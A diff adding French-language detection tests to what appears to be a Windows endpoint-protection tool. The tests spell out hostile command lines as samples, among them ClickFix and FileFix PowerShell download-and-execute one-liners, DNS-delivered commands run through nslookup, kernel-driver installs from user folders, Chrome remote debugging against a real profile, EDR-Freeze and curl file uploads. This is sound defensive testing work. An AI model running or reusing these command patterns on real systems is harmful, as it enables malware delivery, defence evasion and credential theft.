@@ -131,6 +131,10 @@ internal static class ToolTests
         Legit(Sys + "reg.exe", S("reg add ", policies, " /v Enable", "LUA /t REG_DWORD /d 1 /f"), cmd);
         Legit(Sys + "sc.exe", "sc config Spooler start= auto", cmd);
         Noted("création d'un service", Sys + "sc.exe", S("sc create MonService bin", @"Path= ""C:\Program Files\App\svc.exe"""), cmd);
+        Blocked("pilote noyau installé depuis un dossier ordinaire (BYOVD)", Sys + "sc.exe",
+            S("sc create rtk type= ker", @"nel bin", @"Path= C:\Users\Public\rtk64.sys"), cmd);
+        Noted("pilote noyau installé en ligne de commande", Sys + "sc.exe",
+            S("sc create OutilMateriel type= ker", @"nel bin", @"Path= ""C:\Program Files\Outil\outil.sys"""), cmd);
         Legit(Sys + "SecEdit.exe", @"secedit /export /cfg C:\Temp\a.inf", cmd);
         Legit(Sys + @"wbem\mofcomp.exe", @"mofcomp C:\Windows\System32\wbem\cimwin32.mof", cmd);
         Legit(cmd, "cmd /c echo %date:~6,4%", @"C:\Windows\explorer.exe");
@@ -171,8 +175,57 @@ internal static class ToolTests
         truth("Exécuter : PowerShell caché qui télécharge repéré",
             Shields.PersistenceShield.IsDangerousRunCommand(S("powershell -w h", "idden -c \"i", "rm ", web, " | i", "ex\"\\1")), "alerte");
         truth("Exécuter : commandes ordinaires ignorées",
-            !new[] { "cmd", "notepad", "powershell", "regedit", web, @"\\NAS\photos", "control printers" }.Any(Shields.PersistenceShield.IsDangerousRunCommand),
+            !new[] { "cmd", "notepad", "powershell", "regedit", web, @"\\NAS\photos", "control printers", "cmd /c nslookup exemple.fr" }.Any(Shields.PersistenceShield.IsDangerousRunCommand),
             "aucune remarque");
+
+        // ClickFix par DNS (2026) : la commande suivante est cachée dans la réponse d'un serveur DNS désigné.
+        string dnsIp = S("84.21", ".189.20");
+        truth("Exécuter : nslookup vers un serveur DNS désigné repéré",
+            Shields.PersistenceShield.IsDangerousRunCommand(S("cmd /c nsl", "ookup exemple.invalid ", dnsIp)), "alerte");
+        Blocked("ClickFix par DNS (réponse filtrée puis exécutée)", cmd,
+            S("cmd.exe /c \"for /f \"tokens=1,* delims=:\" %a in ('nsl", "ookup exemple.invalid ", dnsIp, " ^| findstr Name') do %b\""), Sys + "explorer.exe");
+        Noted("nslookup vers un serveur DNS inconnu", Sys + "nslookup.exe", S("nsl", "ookup -q=txt exemple.invalid ", dnsIp), cmd);
+        Legit(Sys + "nslookup.exe", "nslookup exemple.fr 8.8.8.8", cmd);
+        Legit(Sys + "nslookup.exe", "nslookup serveur.local 192.168.1.1", cmd);
+
+        // FileFix / ClickFix : commande cachée derrière des espaces et un commentaire rassurant.
+        Blocked("FileFix (barre d'adresse, faux chemin de document)", ps,
+            S("powershell -c \"i", "rm ", web, "a | i", "ex\"", new string(' ', 60), "# C:\\RH\\Interne\\Politique.docx"), Sys + "explorer.exe");
+        Blocked("ClickFix (commentaire « je ne suis pas un robot »)", ps,
+            S("powershell -w h -c \"i", "rm ", web, "a | i", "ex\" # I am not a ro", "bot - reCAPTCHA Verification ID: 4821"), Sys + "explorer.exe");
+        truth("Exécuter : commande déguisée par des espaces repérée",
+            Shields.PersistenceShield.IsDangerousRunCommand(S("powershell -c Get-Date", new string('\u00A0', 40), "# Vérification humaine")), "alerte");
+        Legit(ps, "powershell -NoProfile -File C:\\Scripts\\sauvegarde.ps1 # nightly", Sys + "explorer.exe");
+
+        // Navigateur piloté à distance (voleurs de mots de passe 2024-2026) et EDR-Freeze.
+        string chrome = @"C:\Program Files\Google\Chrome\Application\chrome.exe";
+        string profile = @"C:\Users\Bob\AppData\Local\Google\Chrome\User Data";
+        Blocked("navigateur piloté à distance sur le vrai profil", chrome,
+            S("chrome.exe --remote-debug", "ging-port=9222 --user-data-dir=\"", profile, "\" --headless"), @"C:\Users\Bob\AppData\Local\Temp\x9.exe");
+        Blocked("navigateur caché piloté à distance (profil par défaut)", chrome,
+            S("chrome.exe --headless=new --remote-debug", "ging-port=9222"), @"C:\Users\Bob\AppData\Local\Temp\x9.exe");
+        truth("Navigateur piloté par un outil de test (Puppeteer) : permis",
+            Judge(chrome, S("chrome.exe --headless=new --remote-debug", "ging-port=0 --user-data-dir=C:\\Users\\Bob\\AppData\\Local\\Temp\\puppeteer_dev_chrome_profile-a1"),
+                @"C:\Program Files\nodejs\node.exe").Score < options.SuspiciousThreshold, "aucune remarque");
+        Legit(chrome, "chrome.exe --type=renderer --lang=fr", chrome);
+        Legit(chrome, "chrome.exe https://exemple.fr", Sys + "explorer.exe");
+        Blocked("EDR-Freeze (WerFaultSecure lancé par un programme)", Sys + "WerFaultSecure.exe",
+            "WerFaultSecure.exe /h /pid 4242 /tid 4243 /encfile 812 /cancel 816 /type 268310", @"C:\Users\Bob\Downloads\outil.exe");
+        Legit(Sys + "WerFaultSecure.exe", "WerFaultSecure.exe -u -p 4242 -s 812", Sys + "WerFault.exe");
+
+        // Outils de prise de contrôle à distance (arnaques au faux support, accès cachés).
+        string explorer = @"C:\Windows\explorer.exe";
+        truth("Prise de contrôle : AnyDesk reconnu d'après ses métadonnées", RemoteAdminTools.Match("AnyDesk AnyDesk Software GmbH AnyDesk.exe") == "AnyDesk", "reconnu");
+        truth("Prise de contrôle : « Synchronization », « Collateral » non confondus",
+            RemoteAdminTools.Match("OneDrive Synchronization Microsoft Corporation") is null && RemoteAdminTools.Match("Collateral Viewer lateral") is null, "aucune remarque");
+        truth("Prise de contrôle : ScreenConnect déguisé en facture → alerte forte",
+            RemoteAdminTools.Judge("ScreenConnect", @"C:\Users\Bob\Downloads\Facture_2026.exe", explorer) is { Score: >= 70 }, "alerte");
+        truth("Prise de contrôle : AnyDesk lancé depuis Téléchargements → alerte (rappel des arnaques)",
+            RemoteAdminTools.Judge("AnyDesk", @"C:\Users\Bob\Downloads\AnyDesk.exe", explorer) is { Score: >= 50 and < 80 }, "alerte, pas de blocage");
+        truth("Prise de contrôle : TeamViewer installé dans Program Files → rien",
+            RemoteAdminTools.Judge("TeamViewer", @"C:\Program Files\TeamViewer\TeamViewer.exe", explorer) is null, "aucune remarque");
+        truth("Prise de contrôle : NetSupport caché dans AppData → bloqué",
+            RemoteAdminTools.Judge("NetSupport Manager", @"C:\Users\Bob\AppData\Roaming\Xr7\client32.exe", Sys + "wscript.exe") is { Score: >= 80 }, "lancement refusé");
 
         Watched("curl vers un programme", Sys + "curl.exe", S("curl.exe -L -o setup.exe ", web, "setup.exe"), cmd);
         Watched("curl (envoi)", Sys + "curl.exe", S("curl.exe -F \"file=@C:\\Temp\\a.txt\" ", web), cmd);
@@ -288,6 +341,12 @@ internal static class ToolTests
         truth("Discernement : démarrage normal d'un programme fils", Behavior.BehaviorJudge.IsLaunchThread(true, 100, 100, false), "pas une injection");
         truth("Discernement : thread créé par un autre programme", !Behavior.BehaviorJudge.IsLaunchThread(true, 100, 200, false), "injection étudiée");
         truth("Discernement : thread démarrant hors de tout fichier", !Behavior.BehaviorJudge.IsLaunchThread(true, 100, 100, true), "injection étudiée");
+        // 15/12 (labo) : un démarrage normal examiné avec retard (file d'examen chargée) passait pour une injection dans conhost.exe.
+        var bornAt = new DateTime(2026, 12, 15, 19, 19, 0, DateTimeKind.Utc);
+        truth("Discernement : démarrage examiné 40 s plus tard = toujours un démarrage", Behavior.BehaviorJudge.IsFreshTarget(bornAt.AddSeconds(1), bornAt),
+            "l'âge se mesure à l'heure de l'événement, pas à celle de l'examen");
+        truth("Discernement : thread créé 2 min après le démarrage = étudié", !Behavior.BehaviorJudge.IsFreshTarget(bornAt.AddMinutes(2), bornAt),
+            "un thread tardif dans un autre programme reste un indice");
 
         // Forteresse
         truth("Forteresse : droits verrouillés du service", !SelfDefense.Citadel.BroadAdmin("D:(A;;CCLCSWRPWPDTLOCRSDRCWDWO;;;SY)(A;;CCLCSWRPLOCRRC;;;BA)(A;;CCLCSWLOCRRC;;;IU)"),
